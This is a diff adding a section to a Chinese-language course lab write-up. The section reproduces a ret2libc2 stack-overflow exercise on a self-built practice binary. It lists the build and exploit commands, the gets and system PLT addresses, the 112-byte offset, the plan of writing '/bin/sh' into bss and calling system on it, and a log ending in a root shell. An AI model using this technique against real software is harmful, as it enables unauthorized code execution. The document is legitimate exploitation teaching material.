@@ -306,3 +306,33 @@ PWNED_LITERAL
 ```
 
 要点：探针只在进程启动时恢复 `buf2` 所在页的执行权限（模拟旧内核“可读页自动可执行”的语义），不修改题目二进制、不修改 payload；因此原题利用链（`gets` 溢出 → `strncpy` 写入 `buf2` → `ret` 到 `buf2` 执行 shellcode）被完整复现。
+
+
+## 十一、ret2libc2（补充课堂题，自建等价题）
+
+原始实验包没有 ret2libc2 二进制，本节按课件描述构造等价题（`src/ret2libc2_src/ret2libc2.c`）并复现。
+题目特点：有 `gets` 溢出与 `system@plt`，但二进制内没有 `/bin/sh` 字符串。
+
+```bash
+# 1) 构建等价题（可选；src/bin/ret2libc2 已附带）
+bash src/ret2libc2_src/build.sh
+# 2) 运行 exp：先用 gets 把 /bin/sh 写入 bss，再用 system(bss) 拿 shell
+python3 src/exp/ret2libc2_exp.py
+# 或一键（已包含在 run.sh 默认目标内）
+bash src/run.sh ret2libc2
+```
+
+实测结果（完整日志 `assets/run_ret2libc2.log`）：
+
+```text
+[*] target = .../src/bin/ret2libc2
+[*] gets@plt = 0x8049050  system@plt = 0x8049070  buf2 = 0x804c060
+[*] offset = 0x70 (112)
+[+] 先 gets(buf2) 写入 "/bin/sh"，再 system(buf2)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_RET2LIBC2
+[+] ret2libc2（自建等价题）拿到 shell：True
+[exit code: 0]
+```
+
+注意：shell 执行 `exit` 后，`system` 会返回到 `buf2` 造成 SIGSEGV，这是拿到 shell 之后的预期现象（payload 布局导致），不影响利用成功判定。
